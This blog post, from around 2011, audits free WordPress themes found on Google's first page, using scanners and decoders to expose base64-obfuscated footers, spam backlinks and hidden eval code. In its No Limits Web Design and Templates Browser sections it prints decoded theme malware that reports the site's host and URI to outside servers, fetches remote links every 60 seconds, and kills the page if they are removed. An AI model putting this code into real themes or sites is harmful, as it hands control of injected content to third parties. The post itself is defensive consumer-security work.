@@ -1,0 +1,225 @@
+<div dir="ltr" style="text-align: left;" trbidi="on">Now, <b>armed only with the words “free WordPress themes,” <a href="http://builtbackwards.com/" target="_blank">builtBackwards</a>’ <a href="http://wordpress.org/extend/plugins/tac/" target="_blank">Theme Authenticity Checker Plugin</a> and <a href="http://ocaoimh.ie/about/" target="_blank">Donncha O Caoimh</a>’s <a href="http://wordpress.org/extend/plugins/exploit-scanner/" target="_blank">Exploit Scanner</a></b>, I’m going to take a look through the first page of Google to see <b>just how safe pages ranking for “Free WordPress Themes” are.</b> <br />
+<b><img alt="screenshot of google search bar with &quot;Free WordPress Themes&quot;" class="aligncenter size-full wp-image-44479" height="80" src="http://wpmu.org/wp-content/uploads/2011/01/google_search.png" title="google_search" width="640" /></b><br />
+<blockquote>Note: I am not uploading any of these themes onto my server. Instead I have <a href="http://sixrevisions.com/tutorials/web-development-tutorials/using-xampp-for-local-wordpress-theme-development/" target="_blank">installed xampp</a> and am running WordPress locally on my computer. <b>I don’t advise uploading themes from random websites directly onto your server</b> – you never know what you could catch! There are some nasty diseases out there…..</blockquote><img alt="screenshot of google search for &quot;free wordpress themes&quot;" class="aligncenter size-full wp-image-44480" height="533" src="http://wpmu.org/wp-content/uploads/2011/01/google1.png" title="google" width="494" /><br />
+<h2>1. WordPressThemesBase</h2>WordPress Themes Base is in the lucky position of being the<b> top ranking site</b> for “Free WordPress Themes.” <b>Someone’s been working hard on their SEO!</b>  The blurb at the bottom tells the visitor that unlike other sites  offering free WordPress themes, the themes at WordPress Themes Base are  fresh. Great, there’s nothing better than a fresh theme.<br />
+I downloaded Prinz Branford Magazine. Already things are looking problematic. Branford Magazine is a theme released by <a href="http://www.der-prinz.com/" target="_blank">der Prinz</a>. There is a very old version of the theme which (as far as I can tell) isn’t up-to-date with WordPress 3.0 and a Pro was released earlier this year. That means <b>we’re looking at either a theme that doesn’t work properly with WP 3.0 or a theme that is a knock-off of a pro</b>.<br />
+First thing’s first – install the theme and run it through TAC.<br />
+<img alt="Screenshot of Branford MAgazine TAC" class="aligncenter size-full wp-image-44481" height="289" src="http://wpmu.org/wp-content/uploads/2011/01/BranfordMagTac.png" title="BranfordMagTac" width="640" /><br />
+<b>Encrypted code found!</b> First site on Google and we’ve already come across Base64 :( Poor me….. <b>Base64 is often used to hide malicious code</b>. I can see that the code is in the footer. Let’s take a look at that:<br />
+<img alt="screenshot branford magazine footer" class="aligncenter size-full wp-image-44498" height="80" src="http://wpmu.org/wp-content/uploads/2011/01/BranfordMagfoot.png" title="BranfordMagfoot" width="463" /><br />
+<br />
+Yeah, copyright me, damned right! But what is that Base64 hiding. Here it is in the footer code:<br />
+<img alt="screenshot of branford base64" class="aligncenter size-full wp-image-44497" height="134" src="http://wpmu.org/wp-content/uploads/2011/01/Branfordbase64.png" title="Branfordbase64" width="640" />Lots of blah.<br />
+You can decode this base64 code in two ways :<br />
+<ol><li>You can try <b><a href="http://ottodestruct.com/decoder.php" target="_blank">Otto’s decoder</a></b> – handy!</li>
+<li>You can also do it <b>manually </b>– this involves changing the <code>eval()</code> to an <code>echo()</code> to force whatever’s been hidden out of hiding. <a href="http://wordpress.shadowlantern.com/2009/08/decrypting-footers-base64/" target="_blank">This post will walk you through the process.</a></li>
+</ol>I’ve gone for option 2. Turning my <code>eval()</code> into an <code>echo()</code> produced this result in my footer:<br />
+<img alt="screenshot of decoded branford magazine footer" class="aligncenter size-full wp-image-44496" height="75" src="http://wpmu.org/wp-content/uploads/2011/01/BranfordMagazinefooter.png" title="BranfordMagazinefooter" width="453" /><br />
+Eh? A minute ago it said copyright me!!! Bah! Now there’s something about Free Anti-Virus Downloads. Where did that come from? <b>Hidden by the base64 methinks.</b><br />
+<h3>The Verdict:</h3>I downloaded another 2 themes from this site and they <b>all contained base64 code</b>. Base 64 does not necessarily just hide links. It can also <b>hide malicious code which can run amok on your site.</b>  Not only that but the site, while maintaining that its themes are  fresh, is pushing themes built by other designers that the site owner  has put base64 code into. I contacted Michael Oeser at der Prinz, who  told me that he’s been trying to get in touch with the site about  removing the theme but is having no luck. He’s posted a warning on his own blog about the  dangers of downloading pirate themes. He’s the designer of Branford  Magazine and his advice is to stay well away from sites like this – good  advice!<br />
+<h3>My suggestion:</h3><span style="color: red;"><b><i>Avoid!</i></b></span><br />
+<h2>2. Free WordPress Themes</h2>Another site with free WordPress themes. Great! Just what I need. <b>I’m always after a good freebie</b>.  The first theme on the site is called BeautyStore. I like beauty stores  so I’ll download that. Get it installed and run it through TAC.<br />
+<img alt="screenshot of beauty store tac" class="aligncenter size-full wp-image-44510" height="253" src="http://wpmu.org/wp-content/uploads/2011/01/beautystoretac.png" title="beautystoretac" width="637" /><br />
+More encrypted code!!!<br />
+Here it is in the footer:<br />
+<img alt="screenshot of beauty store footer" class="aligncenter size-full wp-image-44493" height="279" src="http://wpmu.org/wp-content/uploads/2011/01/BeautySTorefooter.png" title="BeautySTorefooter" width="640" /><br />
+For a beauty store it’s <b>not all that beautiful</b>. There are all sorts of encoded functions right in the footer. This time when I turned my <code>eval()</code>s into <code>echo()</code>s I couldn’t get anything to appear. I ran it through a few decoders and it’s far too jumbled up for me :(<br />
+Exploit scanner dislikes it as much as I do:<br />
+<br />
+<img alt="screenshot of beauty store exploit scanner" class="aligncenter size-full wp-image-44492" height="422" src="http://wpmu.org/wp-content/uploads/2011/01/beautystoreexploit.png" title="beautystoreexploit" width="640" /><br />
+All of these came up as severe warnings.<br />
+<h3>The Verdict</h3><b>2nd site on Google and we’re getting more base64</b>. I  downloaded a few other themes which contained static links and no  base64. I guess that this site is a bit hit and miss. However, with the  previous site I could get it decoded and this, no go. A search on some  forums for the pieces of code in the footer indicate that it may be  encrypted code used for hacking :( I ain’t techie enough to know and I  suspect that most WordPress users aren’t either. In that case….<br />
+<h3>My Suggestion</h3><span style="color: red;"><b><i>Avoid!</i></b></span><br />
+<h2>3. Themes2WP</h2>Scanning through the themes on Themes2WP they’ve certainly got some  tempting ones on there. Let’s take a look at Gameliso which looks like a  nicely designed magazine theme.<br />
+<img alt="screenshot of gameliso tac" class="aligncenter size-full wp-image-44509" height="134" src="http://wpmu.org/wp-content/uploads/2011/01/GameLisoTAC.png" title="GameLisoTAC" width="510" />Theme Authenticity Checker says that it has found <b>5 static links</b>. Static links are okay, right? A developer’s got to link back to their site. Here are the links:<br />
+<img alt="screenshot of gameliso static links" class="aligncenter size-full wp-image-44507" height="211" src="http://wpmu.org/wp-content/uploads/2011/01/gamelisostaticlinks.png" title="gamelisostaticlinks" width="640" /><br />
+Hmmmmm… I don’t know about you, but I don’t know if singles sites and  animal care sites have much to do with theme development. Let’s take a  closer look at the code in footer.php:<br />
+<img alt="screenshot of gameliso code" class="aligncenter size-full wp-image-44506" height="246" src="http://wpmu.org/wp-content/uploads/2011/01/Gamelisocode.png" title="Gamelisocode" width="640" /><br />
+There are the links, with the helpful message: “Please do not edit  following code, it may cause your site to stop working.” What useful  information!!!! I would’ve gone and removed the links and broken the  whole thing. Phew.<br />
+Oh wait… I did remove them and <b>the site still seems to be working</b>.<br />
+There’s another link in sidebar.php. Here it is:<br />
+<img alt="screenshot of gameliso static link" class="aligncenter size-full wp-image-44505" height="30" src="http://wpmu.org/wp-content/uploads/2011/01/gamelisosidebarlink.png" title="gamelisosidebarlink" width="571" />Now to check out the styles for ad_lnk:<br />
+<img alt="screenshot of gameliso css" class="aligncenter size-full wp-image-44504" height="119" src="http://wpmu.org/wp-content/uploads/2011/01/gamelisocss.png" title="gamelisocss" width="348" /><br />
+Wow! <b>That’s a link that’s way out in the middle of nowhere</b>. Can’t be for much except back-linking programmes.<br />
+So we’ve checked out the links – let’s run exploit scanner.<br />
+<br />
+<img alt="screenshot of gameliso exploit scanner" class="aligncenter size-full wp-image-44503" height="97" src="http://wpmu.org/wp-content/uploads/2011/01/GameLisoExploitScanner.png" title="GameLisoExploitScanner" width="627" />Gameliso is picked up as containing an <code>eval ()</code> which could be used to execute malicious code. It’s not the type of thing that you want to have showing up in your theme.<br />
+<h3>The Verdict</h3>Nice themes but contain 5 backlinks to random people who you probably  aren’t interested in linking to. It goes so far as to tell you that if  you remove the links your theme won’t work. Of course, we know that this  isn’t true – but a beginner WordPress user might think twice about  removing them. As for the eval function, well it could be harmless but I  don’t know enough about javascript (probably like many average  WordPress users) to tell you if in this case it is or it isn’t.<br />
+<h3>My suggestion</h3><span style="color: red;"><b><i>Avoid!</i></b></span><br />
+<h2>4. FreeWPThemes</h2>After assuming that all sites that aren’t WordPress.org are bad, I  was surprised to find no odd embedded links in any of the themes that I  downloaded from FreeWPThemes. I downloaded 5 themes, from across the  site. And they all had the same links:<br />
+<img alt="screenshot of programme tac" class="aligncenter size-full wp-image-44511" height="237" src="http://wpmu.org/wp-content/uploads/2011/01/programmetac.png" title="programmetac" width="640" />None of these appear at all out of place. So, I felt a bit bad about my assumptions.<br />
+However, I did run the themes against the Theme Check Plugin. The  plugin tests your theme to make sure it’s up to the latest theme review  standards. Here’s how the Programme theme did:<br />
+<img alt="screenshot of programme theme check" class="aligncenter size-full wp-image-44501" height="496" src="http://wpmu.org/wp-content/uploads/2011/01/Programmethemecheck.png" title="Programmethemecheck" width="640" /><br />
+Lots of errors! There’s even more than that but <b>I couldn’t fit them all into the screenshot.</b><br />
+<h3>The Verdict</h3>While the themes from FreeWPThemes might not live up to the exacting standards of the WordPress theme directory, there is <b>nothing malicious about them,</b>  nor is there any backlinks. It may be that you come across things that  aren’t working in quite the way that you want them to but there’s  nothing hidden or evil about them!<br />
+<h3>My suggestion</h3>Okay to use but check to make sure all of the functionality that you need is working.<br />
+<h2>5. WordPress.org</h2><b>Finally! WordPress.org! </b>We all know and love  WordPress.org. It is the safest place to go to get your themes. I guess  the problem that we all have with the theme repository is that <b>many of the themes look like they were made back in the 1600s</b>  (or near enough). This can be frustrating, especially when many of them  don’t work too well with WordPress 3.0. At the bottom of this post I’ll  list some other safe places that are great for themes.<br />
+<h3><img alt="screenshot of wordpress.org appearing in Google SERP" class="aligncenter size-full wp-image-44502" height="90" src="http://wpmu.org/wp-content/uploads/2011/01/wordpress.org_.png" title="wordpress.org" width="568" />The Verdict</h3>A totally trusted and safe place to get your free WordPress themes from.<br />
+<h3>My suggestion</h3>&lt;3<br />
+<h2>6. Themes.Rock Kitty</h2>This site has a picture of a cat playing a guitar. I am easily  pleased by things with cats on them. The first theme that I downloaded  had no advertising links or hidden code in it, nor did the second. But  the third came up with this:<br />
+<img alt="screenshot of funda tac" class="aligncenter size-full wp-image-44514" height="385" src="http://wpmu.org/wp-content/uploads/2011/01/Funda1.png" title="Funda" width="640" /><br />
+<div class="wdca_ad_item wdca_custom_ad"><br />
+<a class="wdca_read_more button" href="http://premium.wpmudev.org/project/wordpress-wiki"></a>  </div>More Base64!<br />
+This time changing my <code>eval()</code>s to <code>echo()</code>s produced this message:<br />
+<img alt="screenshot of fundo message" class="aligncenter size-full wp-image-44515" height="44" src="http://wpmu.org/wp-content/uploads/2011/01/fundomessage.png" title="fundomessage" width="640" />The links at the bottom of the theme appear like this:<br />
+<img alt="screenshot of fundo footer links" class="aligncenter size-full wp-image-44516" height="28" src="http://wpmu.org/wp-content/uploads/2011/01/fundolinks.png" title="fundolinks" width="737" /><br />
+Exploit scanner came up with <b>17 severe warnings for this theme.</b>  Since there are only 4 links showing at the bottom I think we can  assume that this theme is either packed full of hidden backlinks or  there is something else going on.<br />
+<h3>The Verdict</h3>Use this site very carefully. If you are going to download themes  from them install the themes on your local machine and check them out  first. This is another site where you could end up downloading a theme  that hijacks your site. Be careful!<br />
+<h3>My suggestion</h3><span style="color: red;"><b><i>Avoid!</i></b></span><br />
+<h2>7. WP Themes Depot</h2>Another website offering the most up-to-date, fresh, beautiful, free WordPress themes. This time I downloaded <b>the most popular theme on the site, Niferiti, downloaded 980 times</b>. Once again I ran it through TAC and came up with encrypted code:<br />
+<img alt="screenshot of niferiti tac" class="aligncenter size-full wp-image-44491" height="416" src="http://wpmu.org/wp-content/uploads/2011/01/Niferiti.png" title="Niferiti" width="640" /><br />
+After changing the <code>eval()</code> to an <code>echo()</code> I got this message (again):<br />
+<a class="cboxElement" href="http://wpmu.org/wp-content/uploads/2011/01/fundomessage.png" rel="lightbox[44477]" title="neferiti"><img alt="screenshot of neferiti message" class="aligncenter size-full wp-image-44515" height="44" src="http://wpmu.org/wp-content/uploads/2011/01/fundomessage.png" title="neferiti" width="640" /></a>Someone obviously doesn’t want me to get rid of the code. The links appear in the footer like so:<br />
+<img alt="screenshot of nefiriti links" class="aligncenter size-full wp-image-44490" height="21" src="http://wpmu.org/wp-content/uploads/2011/01/nefiritilinks.png" title="nefiritilinks" width="640" /><br />
+<span style="text-decoration: line-through;">It feels a bit  disingenuous to me to say that these are links from family and friends.  Especially since we’ve seen that message before with different links.  But<b> I guess it’s possible that all spammy links come from the same family…… just maybe….. right?</b></span><br />
+Update: Okay, so I mustn’t have been paying attention to that  message. I = doofus! Once again a lesson in reading things properly. In  any case, links, whether family friendly or not, should not be hidden  using encrypted code that is often used to mask other activity.<br />
+<h3>The Verdict</h3>Another site with Base64 in the code. I guess I don’t have to repeat  how untrustworthy code like this is. While it’s one thing for a  developer to include banklinks it’s another when they use base64 to  encode the links. Especially when it’s well known that the code is used  to hide malware.<br />
+<div class="wdca_ad_item wdca_custom_ad"><a class="wdca_read_more button" href="http://premium.wpmudev.org/project/membership"></a>  </div><h3>My suggestion</h3><span style="color: red;"><i><b>Avoid!</b></i></span><br />
+<h2>8. WPRex</h2>I downloaded 5 themes from WPRex, the first two contained static spammy links and three others contained <b>(surprise surprise)</b> base64.<br />
+<img alt="screenshot of pink desire tac" class="aligncenter size-full wp-image-44488" height="200" src="http://wpmu.org/wp-content/uploads/2011/01/pinkdesiretac.png" title="pinkdesiretac" width="640" /><br />
+That’s Pink Desire. This time to decode it I used this <a href="http://www.tareeinternet.com/scripts/decrypt.php" target="_blank">decoder</a>.<br />
+Here’s what it spat out:<br />
+<img alt="screenshot of pink desire decoded" class="aligncenter size-full wp-image-44487" height="303" src="http://wpmu.org/wp-content/uploads/2011/01/pinkdesiredecoded.png" title="pinkdesiredecoded" width="506" />More encrypted links. People do go to quite some lengths to hide their links!<br />
+<h3>The Verdict</h3>Another site that is a bit hit and miss. If you must download themes  from a place like this make sure you check out what it is you have by  using something like TAC. You can also use some of the decoder tools  I’ll list at the bottom to check out what any base64 is hiding.<br />
+<h3>My suggestion</h3><span style="color: red;"><i><b>Avoid!</b></i></span><br />
+<h2>9. No Limits Web Design</h2>While this website has a slightly different name to all of the rest  making me hope for something different, upon landing it has the similar  announcement about all its great free WordPress themes. I downloaded one  of the featured themes – Dark Night – and<b> yet again found more base64 in the theme.</b><br />
+<img alt="screenshot of darknight tac" class="aligncenter size-full wp-image-44486" height="170" src="http://wpmu.org/wp-content/uploads/2011/01/Darknight.png" title="Darknight" width="640" /><br />
+As well as the base64 I found a piece of code starting <code>eval(str_rot13(</code>. <a href="http://rot13-encoder-decoder.waraxe.us/" target="_blank">You can decode that here.</a><br />
+I got these results:<br />
+<img alt="screenshot of darknight str" class="aligncenter size-full wp-image-44484" height="113" src="http://wpmu.org/wp-content/uploads/2011/01/darknightstr.png" title="darknightstr" width="640" />That’s basically the license. However, when I turned the eval to an echo this code appeared at the top of the page:<br />
+<pre>function wp_code() { $default_link_text = "Default"; $link_host[] = "http://www.webspacehosting.com/wp_links/wp_links.php"; $link_host[] = "http://nolimitswebdesign.com/wp_links/wp_links.php"; $l = ""; foreach($link_host as $value) { if($file = @fopen($value."?url=".get_bloginfo('url'), "r")) { while (!feof ($file)) { $line = fgets ($file); $l .= $line; } fclose($file); break; } else { if ($value == end($link_host)) { $l=$default_link_text; } } } return $l; } function check_wp_code_sidebar() { $uri = strtolower($_SERVER["REQUEST_URI"]); if(is_admin() || substr_count($uri, "wp-admin") &gt; 0 || substr_count($uri, "wp-login") &gt; 0 ) { } else { $l=""; $f = dirname(__file__) . "/sidebar.php"; $fd = fopen($f, "r"); $c = fread($fd, filesize($f)); fclose($fd); if (strpos($c, $l) == 0) { die; } } } check_wp_code_sidebar();</pre>I got one of our lovely Incsubbers to take a look at it and he translated it as:<br />
+<pre>function wp_code() {
+  $default_link_text = "Default";
+  $link_host[] = "http://www.webspacehosting.com/wp_links/wp_links.php";
+  $link_host[] = "http://nolimitswebdesign.com/wp_links/wp_links.php";
+  $l = "";
+  foreach($link_host as $value) {
+   if($file = @fopen($value."?url=".get_bloginfo('url'), "r")) {
+    while (!feof ($file)) {
+     $line = fgets ($file);
+     $l .= $line;
+    }
+    fclose($file);
+    break;
+   } else {
+    if ($value == end($link_host)) {
+     $l=$default_link_text;
+    }
+   }
+  }
+  return $l;
+ } 
+ function check_wp_code_sidebar() {
+  $uri = strtolower($_SERVER["REQUEST_URI"]);
+  if(is_admin() || substr_count($uri, "wp-admin") &gt; 0 || substr_count($uri, "wp-login") &gt; 0 ) {
+  } else {
+   $l="";
+   $f = dirname(__file__) . "/sidebar.php";
+   $fd = fopen($f, "r");
+   $c = fread($fd, filesize($f));
+   fclose($fd);
+   if (strpos($c, $l) == 0) { die; }
+  }
+ } 
+ check_wp_code_sidebar();</pre>The theme is <b>pulling urls into the sidebar</b>, if they don’t appear then die. Poor site :(<br />
+<div class="wdca_ad_item wdca_custom_ad"><br />
+<a class="wdca_read_more button" href="http://premium.wpmudev.org/project/e-commerce"></a>  </div>Here’s what exploit scanner has to say:<br />
+<h3><img alt="Screenshot of darknight exploit scan" class="aligncenter size-full wp-image-44483" height="259" src="http://wpmu.org/wp-content/uploads/2011/01/Darknightexploitscan.png" title="Darknightexploitscan" width="617" />The Verdict</h3>Another site using base64, <b>another one to stay out of the way of.</b> This one is even more encrypted than the others, which ended up showing much more quickly what they are up to.<br />
+<h3>My suggestion</h3><span style="color: red;"><i><b>Avoid!</b></i></span><br />
+Phew… getting to the end now… this is exhausting!<br />
+<h2>10. Templates Browser</h2>Nearly at the end! Actually I did a little search about Templates Browser and found<a href="http://www.onnoot.com/wiki/templatesbrowser.com_distributes_malware" target="_blank"> <b>this post</b></a>. So we can already guess what’s going to happen here. I downloaded the Dropshadow theme, which is actually by <a href="http://www.briangardner.com/" target="_blank">Brian Gardner</a>  but which you can no longer get from his site (probably because it’s  pretty old and not WP 3.0 compatible). Although the TAC only found  static links like so:<br />
+<img alt="Screenshot of dropshadow tac" class="aligncenter size-full wp-image-44482" height="453" src="http://wpmu.org/wp-content/uploads/2011/01/dropshadowtac.png" title="dropshadowtac" width="640" /><br />
+The static link in the footer is a huge piece of PHP. The source code  of the site reveals that it is calling a link to a casino site.  However, it has some write elements which make me more suspicious. I got  my friendly Incsubber to partially decode it:<br />
+<pre>1. get_col("SELECT option_value FROM $wpdb-&gt;options WHERE option_name='l_time_code'");
+3. $l_code = $wpdb-&gt;get_col("SELECT option_value FROM $wpdb-&gt;options WHERE option_name='l_code'");
+4.
+5. if (empty($l_time_code)) {
+6.         $wpdb-&gt;query("INSERT INTO $wpdb-&gt;options (option_name, option_value, autoload) VALUES ('l_time_code', '0', 'no')");
+7.         $new_time_code = 0;
+8. } else
+9.         $new_time_code = intval($l_time_code[0]);
+10.
+11. if (empty($l_code)) {
+12.         $wpdb-&gt;query("INSERT INTO $wpdb-&gt;options (option_name, option_value, autoload) VALUES ('l_code', '
+', 'no')");
+13.         $new_l_code = '
+';
+14. } else $new_l_code = $l_code[0];
+15.
+16. if ( ( time() - $new_time_code ) &gt;= 60 ) {
+17.         $R39C188653EA53DBD6E3F1D3915EDAC0C = "com";
+18.         $R8088818E3E46A17C12F2EE42EB12D7AC = "1.";
+19.         $R7B934F06258B8BA3608E30CDE9EA1035 = "xpstatz";
+20.         $xps = "xps.";
+21.         $url = "$R8088818E3E46A17C12F2EE42EB12D7AC$R7B934F06258B8BA3608E30CDE9EA1035.$R39C188653EA53DBD6E3F1D3915EDAC0C";
+22.         $page = "/".$xps."php?h=" . urlencode($_SERVER['HTTP_HOST']) . "&amp;u=" . urlencode($_SERVER['REQUEST_URI']);
+23.
+24.         //1.xpstatz.com/xps.php?h=host&amp;u=uri
+25.
+26.         if (ini_get('allow_url_fopen')) {
+27.                 $new_l_code = @file_get_contents("http://" . $url . $page);
+28.         }
+29.         else {
+30.                 $RF500F4A848E2EB2F8AAC3A6734D7EC38 = @fsockopen($url, '80', $R87844B1C6FC922407E6020B6B224950F, $R1966719AEC0096F98BA934D649A6E28D, 30);
+31.
+32.                 if ($RF500F4A848E2EB2F8AAC3A6734D7EC38) {
+33.                         @stream_set_timeout($RF500F4A848E2EB2F8AAC3A6734D7EC38, 60);
+34.                         @fwrite($RF500F4A848E2EB2F8AAC3A6734D7EC38, "GET $page HTTP/1.1\r\n");
+35.                         @fwrite($RF500F4A848E2EB2F8AAC3A6734D7EC38, "Host: $url\r\n");
+36.                         @fwrite($RF500F4A848E2EB2F8AAC3A6734D7EC38, "Connection: Close\r\n\r\n");
+37.                         $new_l_code = "";
+38.                         while(!feof($RF500F4A848E2EB2F8AAC3A6734D7EC38)) {
+39.                                 $new_l_code .= @fgets($RF500F4A848E2EB2F8AAC3A6734D7EC38, 1024);
+40.                         }
+41.                         $new_l_code = trim(strstr($new_l_code, "\r\n\r\n"));
+42.                 }
+43.                 @fclose($RF500F4A848E2EB2F8AAC3A6734D7EC38);
+44.         }
+45.         if ( strpos($new_l_code, '[/]') ) {
+46.                 $new_time_code = time();
+47.                 $R54997E66281827CBC285597040554FCC = mysql_escape_string($new_l_code);
+48.                 $wpdb-&gt;query("UPDATE $wpdb-&gt;options SET option_value=$new_time_code WHERE option_name='l_time_code'");     $wpdb-&gt;query("UPDATE $wpdb-&gt;options SET option_value='$R54997E66281827CBC285597040554FCC' WHERE option_name='l_code'");
+49. }
+50.
+51. }
+52. if ( strpos($new_l_code, '[/]') ) {
+53.         $R3CB9CDAED257453CFA56B9EF81B44C57 = strpos($new_l_code, '[]') + 2;
+54.         $R24D59CD0B76A27B85F35D40A3CF6EC37 = strrpos($new_l_code, '[/]');
+55.         echo substr($new_l_code, $R3CB9CDAED257453CFA56B9EF81B44C57, $R24D59CD0B76A27B85F35D40A3CF6EC37-$R3CB9CDAED257453CFA56B9EF81B44C57);
+56.         $RE762F29BDD39FF0A2ADF9AF4E6885799 = 1;
+57. }
+58. ?&gt;</pre>Doesn’t mean a whole lot to me either….<br />
+But it stores the links in <code>wp_options</code> and checks every  60 seconds to grab the code from an external site. Then it updates the  timecodes and links in the options table before outputting them in the  footer.<br />
+Basically <b>a much more complex method of doing everything that we’ve seen already.</b><br />
+<h3>The Verdict</h3>Things are already looking suspicious when<b> another site is claiming that Templates Browser contains malware.</b> And even more suspicious when they’re <b>hawking an old theme </b>which  has been designed by an established WordPress designer. All of that  code in the footer is not good, and is another way of taking control of  your site.<br />
+<h3>My suggestion</h3><i><span style="color: red;"><b>Avoid!</b></span></i><br />
+Here’s a video from <a href="http://www.themelab.com/" target="_blank">ThemeLab </a>which does what I did, but quicker!<br />
+<br />
+<h2>Conclusion</h2>Out of the ten sites on the first page of Google, here are the stats:<br />
+<ul><li>Safe: <span style="color: red;">1</span></li>
+<li>Iffy: <span style="color: red;">1</span></li>
+<li>Avoid:<span style="color: red;"> 8</span></li>
+</ul><b>8 out of 10 sites included base64 </b>encoding in their  themes. The average WordPress user no doubt knows that Google isn’t the  best place to find themes but the stats on these sites show that there  are thousands of people downloading them and using them on their  websites. <b>Someone who has come to WordPress on the first time is more than likely to type “free WordPress themes” into Google</b>  to find a site that gives them what they want. Unfortunately they’re  more than likely to end up with spammy links, at best, on their site.<br />
+<div class="wdca_ad_item wdca_custom_ad"><br />
+<a class="wdca_read_more button" href="http://premium.wpmudev.org/project/wordpress-google-maps-plugin"></a>  </div>Of course, <b>the WordPress Theme Directory can be frustrating in its lack of themes that work with WordPress 3.0</b>.  Many of the themes look a little out of date and lots look very bloggy.  Here are some trusted sites where you can find free WordPress themes.<br />
+<h2>Free Themes</h2><ul><li><a href="http://themeshaper.com/" target="_blank">Theme Shaper</a></li>
+<li><a href="http://themehybrid.com/" target="_blank">Theme Hybrid</a></li>
+<li><a href="http://www.arrastheme.com/" target="_blank">Arras Theme</a></li>
+<li><a href="http://www.smashingmagazine.com/tag/wordpress/" target="_blank">Smashing Magazine</a></li>
+</ul><h2>Premium Sites with some Free WordPress Themes</h2><ul><li><a href="http://graphpaperpress.com/" target="_blank">Graph Paper Press</a></li>
+<li><a href="http://www.woothemes.com/themes/free/" target="_blank">Woo Themes</a></li>
+</ul>There are plenty more so look around! Don’t type free WordPress themes into Google though!<br />
+<blockquote>Tip: A legitimate site offering free WordPress themes will not have the word “WordPress” in its url. <b>WordPress is trademarked</b> and if a site is going to violate trademarks it’s likely to be unscrupulous about inserting spam and other code into themes. <a href="http://wordpress.org/about/domains/" target="_blank">Here’s what WordPress have to say about it.</a> (thanks to <a href="http://www.studiojmc.com/" target="_blank">Jim </a>- see comments below – for correcting me on that!!!!)</blockquote><h2>Decoders</h2>If you are investigating a theme that you think is suspicious <b>you might find the following decoding tools helpful </b>(<a href="http://wordpress.org/support/topic/encrypted-theme-heres-how-to-decode-it" target="_blank">source</a>):<br />
+<ul><li><code>$o=</code> <a href="http://ottodestruct.com/decoder.php" target="_blank">Otto’s decoder </a></li>
+<li><code> <a href="http://www.tareeinternet.com/scripts/byterun.php" target="_blank">$_F=__FILE__: </a></code></li>
+<li><code> <a href="http://www.tareeinternet.com/scripts/decrypt.php" target="_blank">eval(gzinflate(base64_decode('...')));:</a></code></li>
+<li><code> <a href="http://rot13-encoder-decoder.waraxe.us/" target="_blank">eval(str_rot13(' ... '));</a></code></li>
+<li><a href="http://cyko.decodethe.net/" target="_blank">Other codes</a></li>
+<li><a href="http://wordpress.shadowlantern.com/2009/08/decrypting-footers-base64/" target="_blank">Manual base64 decode</a></li>
+</ul><h2>Useful Plugins</h2><ul><li><a href="http://wordpress.org/extend/plugins/tac/" target="_blank">Theme Authenticity Checker</a></li>
+<li><a href="http://wordpress.org/extend/plugins/exploit-scanner/" target="_blank">Exploit Scanner</a></li>
+<li><a href="http://wordpress.org/extend/plugins/theme-check/" target="_blank">Theme Check</a></li>
+</ul><h2>Further Reading</h2><ul><li><a href="http://www.chipbennett.net/2010/12/10/only-download-wordpress-themes-from-trusted-sources/?doing_wp_cron" target="_blank">Chip Bennett analyses the top 30 sites&nbsp; ranking for WordPress Themes on Google</a></li>
+<li><a href="http://ottopress.com/2010/anatomy-of-a-theme-malware/" target="_blank">Otto on the Anatomy of a Theme Malware</a></li>
+<li><a href="http://www.themelab.com/2009/12/08/stop-downloading-wordpress-themes-from-shady-sites/" target="_blank">ThemeLab on why you should stop downloading WordPress Themes from shady sites</a></li>
+</ul></div>
